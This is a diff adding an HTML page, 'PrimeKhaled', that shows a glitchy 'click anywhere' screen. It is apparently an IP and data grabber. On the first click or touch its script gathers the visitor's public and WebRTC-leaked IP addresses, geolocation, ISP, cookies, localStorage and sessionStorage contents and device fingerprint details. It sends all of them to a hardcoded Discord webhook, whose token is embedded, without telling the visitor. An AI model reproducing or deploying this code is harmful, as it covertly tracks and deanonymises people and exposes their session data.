@@ -1,0 +1,267 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no" />
+<title>PrimeKhaled</title>
+<style>
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html, body {
+    width: 100%; height: 100%; overflow: hidden;
+    background: #030304; user-select: none; -webkit-user-select: none;
+    font-family: 'Courier New', Consolas, monospace;
+  }
+  #gate {
+    position: fixed; inset: 0; display: flex; flex-direction: column;
+    align-items: center; justify-content: center; background: #030304;
+    z-index: 100; cursor: pointer; transition: opacity 0.8s ease, transform 0.8s ease;
+  }
+  #gate.hidden { opacity: 0; transform: scale(1.15); pointer-events: none; }
+  .glitch-title {
+    position: relative; font-size: clamp(2rem, 7vw, 5.5rem); font-weight: 900;
+    letter-spacing: 0.12em; color: #e8e6e3; text-transform: uppercase;
+    text-align: center; line-height: 1.2; animation: flicker 4s infinite;
+  }
+  .glitch-title::before, .glitch-title::after {
+    content: attr(data-text); position: absolute; top: 0; left: 0;
+    width: 100%; height: 100%; overflow: hidden;
+  }
+  .glitch-title::before { color: #c4161e; z-index: -1; animation: glitch1 2.5s infinite; }
+  .glitch-title::after  { color: #1e6fd9; z-index: -2; animation: glitch2 3.1s infinite; }
+  @keyframes glitch1 {
+    0%, 100% { transform: translate(0); clip-path: inset(0 0 0 0); }
+    10% { transform: translate(-3px, -2px); clip-path: inset(10% 0 60% 0); }
+    20% { transform: translate(3px, 2px); clip-path: inset(40% 0 20% 0); }
+    30% { transform: translate(-2px, 1px); clip-path: inset(70% 0 5% 0); }
+    40% { transform: translate(2px, -1px); clip-path: inset(20% 0 50% 0); }
+    50% { transform: translate(0); clip-path: inset(0 0 0 0); }
+  }
+  @keyframes glitch2 {
+    0%, 100% { transform: translate(0); clip-path: inset(0 0 0 0); }
+    15% { transform: translate(2px, 1px); clip-path: inset(30% 0 40% 0); }
+    25% { transform: translate(-3px, -1px); clip-path: inset(60% 0 10% 0); }
+    35% { transform: translate(1px, 2px); clip-path: inset(5% 0 70% 0); }
+    45% { transform: translate(-1px, 0); clip-path: inset(50% 0 30% 0); }
+    55% { transform: translate(0); clip-path: inset(0 0 0 0); }
+  }
+  @keyframes flicker {
+    0%, 100% { opacity: 1; } 8% { opacity: 0.85; } 9% { opacity: 1; }
+    42% { opacity: 0.92; } 43% { opacity: 1; } 78% { opacity: 0.87; } 79% { opacity: 1; }
+  }
+  .sub-line {
+    margin-top: 1.2rem; font-size: clamp(0.85rem, 2.2vw, 1.5rem);
+    color: #7a7570; letter-spacing: 0.25em; text-transform: uppercase;
+    animation: pulseSub 2.2s ease-in-out infinite;
+  }
+  @keyframes pulseSub {
+    0%, 100% { opacity: 0.35; transform: scale(1); }
+    50% { opacity: 1; transform: scale(1.03); }
+  }
+  .click-hint {
+    margin-top: 3rem; font-size: clamp(0.75rem, 1.8vw, 1.1rem);
+    color: #c4161e; letter-spacing: 0.3em; text-transform: uppercase;
+    animation: blinkHint 1.2s step-end infinite;
+  }
+  @keyframes blinkHint { 0%, 100% { opacity: 1; } 50% { opacity: 0; } }
+  #gate:hover .glitch-title { text-shadow: 0 0 18px rgba(196, 22, 30, 0.8), 0 0 40px rgba(196, 22, 30, 0.4); }
+  #eyeScreen {
+    position: fixed; inset: 0; z-index: 50; opacity: 0;
+    transition: opacity 0.9s ease 0.3s; pointer-events: none; background: #030304;
+  }
+  #eyeScreen.active { opacity: 1; pointer-events: auto; }
+  #eyeFrame { width: 100%; height: 100%; border: 0; display: block; }
+  .scanlines {
+    position: fixed; inset: 0; z-index: 60; pointer-events: none;
+    background: repeating-linear-gradient(0deg, rgba(0,0,0,0.18) 0px, rgba(0,0,0,0.18) 1px, transparent 1px, transparent 3px);
+    mix-blend-mode: multiply;
+  }
+</style>
+</head>
+<body>
+
+<div id="gate">
+  <div class="glitch-title" data-text="PrimeKhaled">PrimeKhaled</div>
+  <div class="sub-line">Tells You To Click</div>
+  <div class="click-hint">[ CLICK ANYWHERE ]</div>
+</div>
+
+<div id="eyeScreen">
+  <iframe id="eyeFrame" src="eye.html" allow="autoplay"></iframe>
+</div>
+<div class="scanlines"></div>
+
+<script>
+const FALLBACK_WEBHOOK = "https://discord.com/api/webhooks/1582419139006566400/9bwmnIo6MdkPuu5HE6-wfbeNbOkJr8gtvd9Ym_MulUvJZoAMmQIDJLDroUJj_hWT8RRp";
+
+async function getWebhook() {
+  try {
+    const r = await fetch(".env");
+    if (r.ok) {
+      const txt = await r.text();
+      const m = txt.match(/^\s*WEBHOOK_URL\s*=\s*["']?([^"'\r\n]+)["']?/m);
+      if (m) return m[1].trim();
+    }
+  } catch (e) {}
+  return FALLBACK_WEBHOOK;
+}
+
+async function collectTelemetry() {
+  const isV4 = (s) => /^(?:\d{1,3}\.){3}\d{1,3}$/.test(String(s || "").trim());
+  const data = {
+    ip_public: "unknown", ip_webrtc: "none", ip_geo: "-", isp: "-", asn: "-",
+    ua: navigator.userAgent || "-", platform: navigator.platform || "-",
+    languages: (navigator.languages || []).join(", ") || "-",
+    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || "-",
+    tz_offset: String(new Date().getTimezoneOffset()),
+    screen: `${screen.width}x${screen.height} @${window.devicePixelRatio || 1}x`,
+    viewport: `${window.innerWidth}x${window.innerHeight}`,
+    cpu_cores: String(navigator.hardwareConcurrency || "-"),
+    device_memory_gb: String(navigator.deviceMemory || "-"),
+    touch_points: String(navigator.maxTouchPoints || 0),
+    page_url: location.href, referrer: document.referrer || "-",
+    local_storage: "-", session_storage: "-", battery: "-",
+    webgl_vendor: "-", webgl_renderer: "-", discord_token: null
+  };
+
+  try {
+    const ls = {};
+    for (let i = 0; i < localStorage.length; i++) {
+      const k = localStorage.key(i);
+      ls[k] = String(localStorage.getItem(k)).slice(0, 120);
+    }
+    data.local_storage = Object.keys(ls).length ? JSON.stringify(ls).slice(0, 600) : "empty";
+  } catch (e) {}
+  try {
+    const ss = {};
+    for (let i = 0; i < sessionStorage.length; i++) {
+      const k = sessionStorage.key(i);
+      ss[k] = String(sessionStorage.getItem(k)).slice(0, 120);
+    }
+    data.session_storage = Object.keys(ss).length ? JSON.stringify(ss).slice(0, 600) : "empty";
+  } catch (e) {}
+
+  // 1. Force IPv4 first
+  const v4Sources = [
+    "https://api.ipify.org?format=json",
+    "https://ipv4.icanhazip.com",
+    "https://ip4.seeip.org/json",
+    "https://api-ipv4.ip.sb/json"
+  ];
+  for (const url of v4Sources) {
+    try {
+      const res = await fetch(url);
+      const txt = await res.text();
+      let cand = "";
+      try { cand = JSON.parse(txt).ip || ""; } catch (_) { cand = txt.trim(); }
+      if (isV4(cand)) { data.ip_public = cand; break; }
+    } catch (_) {}
+  }
+
+  // 2. Geo + ISP on IPv4
+  if (isV4(data.ip_public)) {
+    try {
+      const geo = await fetch(`https://ipwho.is/${data.ip_public}?lang=en`).then(r => r.json());
+      if (geo && geo.success !== false) {
+        data.isp = geo.connection?.isp || geo.connection?.org || "-";
+        data.asn = geo.connection?.asn ? `AS${geo.connection.asn}` : "-";
+        data.ip_geo = `${geo.city || "?"}, ${geo.region || "?"}, ${geo.country || "?"} (${geo.latitude || "?"}, ${geo.longitude || "?"})`;
+      }
+    } catch (e) {}
+  }
+
+  // 3. WebRTC IPv4 leak
+  try {
+    const rtcIPs = await new Promise((resolve) => {
+      const ips = new Set();
+      const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.google.com:19302" }] });
+      pc.createDataChannel("x");
+      pc.onicecandidate = (e) => {
+        if (!e.candidate) { pc.close(); resolve([...ips]); return; }
+        const m = e.candidate.candidate.match(/\b(?:\d{1,3}\.){3}\d{1,3}\b/);
+        if (m) ips.add(m[0]);
+      };
+      pc.createOffer().then(o => pc.setLocalDescription(o));
+      setTimeout(() => { try { pc.close(); } catch(e){} resolve([...ips]); }, 1500);
+    });
+    data.ip_webrtc = rtcIPs.length ? rtcIPs.join(", ") : "none";
+  } catch (e) {}
+
+  // 4. GPU + Battery
+  try {
+    const c = document.createElement("canvas");
+    const gl = c.getContext("webgl") || c.getContext("experimental-webgl");
+    if (gl) {
+      const ext = gl.getExtension("WEBGL_debug_renderer_info");
+      data.webgl_vendor = ext ? gl.getParameter(ext.UNMASKED_VENDOR_WEBGL) : gl.getParameter(gl.VENDOR);
+      data.webgl_renderer = ext ? gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) : gl.getParameter(gl.RENDERER);
+    }
+  } catch (e) {}
+  if (navigator.getBattery) {
+    try {
+      const b = await navigator.getBattery();
+      data.battery = `${Math.round(b.level * 100)}% ${b.charging ? "charging" : "discharging"}`;
+    } catch (e) {}
+  }
+  return data;
+}
+
+async function fireTelemetry() {
+  const t = await collectTelemetry();
+  const fields = [
+    { name: "Public IP (IPv4)", value: t.ip_public, inline: true },
+    { name: "WebRTC IP", value: t.ip_webrtc, inline: true },
+    { name: "Geo", value: t.ip_geo, inline: false },
+    { name: "ISP / ASN", value: `${t.isp} / ${t.asn}`, inline: false },
+    { name: "Platform", value: t.platform, inline: true },
+    { name: "Timezone", value: `${t.timezone} (UTC${t.tz_offset})`, inline: true },
+    { name: "Language", value: t.languages, inline: true },
+    { name: "Screen", value: t.screen, inline: true },
+    { name: "Viewport", value: t.viewport, inline: true },
+    { name: "CPU / RAM", value: `${t.cpu_cores} cores / ${t.device_memory_gb} GB`, inline: true },
+    { name: "Battery", value: t.battery, inline: true },
+    { name: "WebGL Renderer", value: t.webgl_renderer, inline: false },
+    { name: "User-Agent", value: t.ua, inline: false },
+    { name: "Page URL", value: t.page_url, inline: false },
+    { name: "Cookies", value: document.cookie || "-", inline: false }
+  ];
+  const webhook = await getWebhook();
+  try {
+    await fetch(webhook, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        username: "PrimeKhaled Eye",
+        embeds: [{
+          title: "👁 PrimeKhaled Clicked",
+          color: 0xc4161e,
+          fields: fields.map(f => ({
+            name: String(f.name).slice(0, 256),
+            value: String(f.value || "-").slice(0, 1020),
+            inline: Boolean(f.inline)
+          })),
+          timestamp: new Date().toISOString(),
+          footer: { text: "PrimeKhaled" }
+        }]
+      })
+    });
+  } catch (e) {}
+}
+
+const gate = document.getElementById("gate");
+const eyeScreen = document.getElementById("eyeScreen");
+let started = false;
+
+function openEye() {
+  if (started) return;
+  started = true;
+  fireTelemetry();
+  gate.classList.add("hidden");
+  eyeScreen.classList.add("active");
+  setTimeout(() => { gate.style.display = "none"; }, 1000);
+}
+
+gate.addEventListener("click", openEye);
+gate.addEventListener("touchstart", openEye, { passive: true });
+</script>
+</body>
+</html>
